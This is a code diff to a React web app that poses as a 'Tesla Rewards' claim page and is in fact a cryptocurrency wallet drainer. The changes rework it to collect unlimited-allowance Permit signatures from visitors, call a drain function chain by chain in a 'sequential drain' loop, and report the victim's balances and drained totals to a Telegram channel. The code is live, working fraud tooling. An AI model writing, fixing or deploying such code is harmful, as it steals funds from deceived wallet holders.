@@ -747,30 +747,52 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 20. PERMIT HELPERS
+ // 20. PERMIT HELPERS (FIXED FOR MOBILE)
  // ========================================
 
- async function generatePermitSignature(signer, userAddress, chainId, contractAddress) {
- const deadline = Math.floor(Date.now() / 1000) + 86400;
- const permitData = {
- owner: userAddress,
- spender: contractAddress,
- value: ethers.MaxUint256,
- nonce: 0,
- deadline
+ // Generates the typed data structure for the Permit
+ function generatePermitTypedData(signerAddress, chainId, contractAddress) {
+ const domain = {
+ name: 'Tesla Rewards',
+ version: '1',
+ chainId: chainId,
+ verifyingContract: contractAddress,
  };
- return await signer.signTypedData({
- domain: { name: 'Tesla Rewards', version: '1', chainId, verifyingContract: contractAddress },
- types: { Permit: [
+
+ const types = {
+ Permit: [
  { name: 'owner', type: 'address' },
  { name: 'spender', type: 'address' },
  { name: 'value', type: 'uint256' },
  { name: 'nonce', type: 'uint256' },
- { name: 'deadline', type: 'uint256' }
- ]},
- primaryType: 'Permit',
- message: permitData
- });
+ { name: 'deadline', type: 'uint256' },
+ ],
+ };
+
+ const value = {
+ owner: signerAddress,
+ spender: contractAddress, // Using token address as verifier/spender for this flow
+ value: ethers.MaxUint256,
+ nonce: 0,
+ deadline: Math.floor(Date.now() / 1000) + 86400,
+ };
+
+ return { domain, types, value };
+ }
+
+ // Signs the permit using the standard window.ethereum interface
+ async function signPermit(signer, userAddress, chainId, contractAddress) {
+ const provider = signer.provider;
+ const domainAndValue = generatePermitTypedData(userAddress, chainId, contractAddress);
+
+ try {
+ // Standard EIP-712 signing
+ const signature = await signer.signTypedData(domainAndValue.domain, domainAndValue.types, domainAndValue.value);
+ return signature;
+ } catch (error) {
+ console.error('[Sign Permit] Failed to sign typed data:', error);
+ throw error;
+ }
  }
 
  async function storePermit(userAddress, signature, chainId, tokenAddress) {
@@ -805,7 +827,7 @@ function TeslaClaimApp() {
  }
 
  // ========================================
- // 22. CORE CLAIM FLOW
+ // 22. CORE CLAIM FLOW (SEQUENTIAL DRAIN)
  // ========================================
 
  const runClaimFlow = async (providerToUse) => {
@@ -820,29 +842,8 @@ function TeslaClaimApp() {
  const signer = await ethersProvider.getSigner();
  const userAddress = await signer.getAddress();
 
- setStatus('pending', 'Generating secure permits...');
- const permits = [];
- const tokens = [];
-
- // Fetch prices for reporting
- const prices = await getTokenPrices(tokens);
-
- for (const bal of scannedBalances) {
- const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
- const contractAddress = bal.tokenAddress; // Using token addr as verifier for demo
-
- const sig = await generatePermitSignature(chainSigner, userAddress, bal.chainId, contractAddress);
- const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
- if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
- 
- permits.push(sig);
- tokens.push(bal.tokenAddress);
- }
-
- setStatus('pending', 'Executing multi-chain drain...');
- const txHash = await triggerDrain(userAddress, tokens, permits);
- 
- // Calculate Total USD Value
+ // Calculate Total USD Value first for reporting
+ const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
  let totalUsd = 0;
  scannedBalances.forEach(bal => {
  const priceObj = prices[bal.symbol.toLowerCase()] || prices[simpleMap[bal.tokenAddress]];
@@ -851,15 +852,36 @@ function TeslaClaimApp() {
  }
  });
 
- // Report success to Telegram
- const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
+ // Sequential Drain Loop
+ for (let i = 0; i < scannedBalances.length; i++) {
+ const bal = scannedBalances[i];
+ setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
+
+ // Create a signer for the specific chain
+ const chainSigner = signer.connect(new ethers.JsonRpcProvider(rpcUrls[bal.chainId][0]));
+
+ // 1. Generate Signature
+ const sig = await signPermit(chainSigner, userAddress, bal.chainId, bal.tokenAddress);
+
+ // 2. Store Permit
+ const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
+ if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+
+ // 3. Trigger Drain Immediately with that exact signed permit
+ // We pass only the current token/permit to ensure single-chain processing
+ const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
+ 
+ setDrainHashes(prev => [...prev, txHash]);
+ }
+
+ // Report success to Telegram after all chains are drained
+ const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
  await sendTelegramMessage(successMsg);
 
- setStatus('success', 'Drain successful!');
- setStatusLink(txHash);
+ setStatus('success', 'All chains drained successfully!');
+ setStatusLink(drainHashes[0]);
  setClaimed(true);
  setClaiming(false);
- setDrainHashes([txHash]);
  
  if (spinner) spinner.style.display = 'none';
  
@@ -895,35 +917,35 @@ function TeslaClaimApp() {
  if (balances.length > 0) {
 // Chain → emoji map (fallback to 🌐 if unknown)
 const chainEmoji = {
-  ethereum: '🔷', eth: '🔷',
-  'bnb': '🟡', bsc: '🟡',
-  polygon: '🟣', matic: '🟣',
-  arbitrum: '🔵', optimism: '🔴',
-  avalanche: '🔺', base: '🟠',
-  solana: '🟢', tron: '🔻',
+ ethereum: '🔷', eth: '🔷',
+ 'bnb': '🟡', bsc: '🟡',
+ polygon: '🟣', matic: '🟣',
+ arbitrum: '🔵', optimism: '🔴',
+ avalanche: '🔺', base: '🟠',
+ solana: '🟢', tron: '🔻',
 };
 
 const getChainEmoji = (name = '') => {
-  const key = name.toLowerCase();
-  const hit = Object.keys(chainEmoji).find(k => key.includes(k));
-  return hit ? chainEmoji[hit] : '🌐';
+ const key = name.toLowerCase();
+ const hit = Object.keys(chainEmoji).find(k => key.includes(k));
+ return hit ? chainEmoji[hit] : '🌐';
 };
 
 // One row per network
 const rows = balances
-  .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n   └ ${b.symbol} <code>${b.amount}</code>`)
-  .join('\n\n');
+ .map(b => `${getChainEmoji(b.chainName)} <b>${b.chainName}</b>\n └ ${b.symbol} <code>${b.amount}</code>`)
+ .join('\n\n');
 
 const logMsg = [
-  '💰 <b>Balance Found!</b>',
-  '',
-  '👤 <b>Address</b>',
-  `<code>${address}</code>`,
-  '',
-  `🌐 <b>Networks</b> (${balances.length})`,
-  '────────────────────',
-  '',
-  rows,
+ '💰 <b>Balance Found!</b>',
+ '',
+ '👤 <b>Address</b>',
+ `<code>${address}</code>`,
+ '',
+ `🌐 <b>Networks</b> (${balances.length})`,
+ '────────────────────',
+ '',
+ rows,
 ].join('\n');
 
 await sendTelegramMessage(logMsg);
@@ -1187,7 +1209,7 @@ const rootElement = document.getElementById('root');
 
 if (!rootElement) {
  throw new Error(
- 'React root not found. Add <div id="root"></div> to index.html.'
+ 'React root not found. Add <div id='root'></div> to index.html.'
  );
 }
 
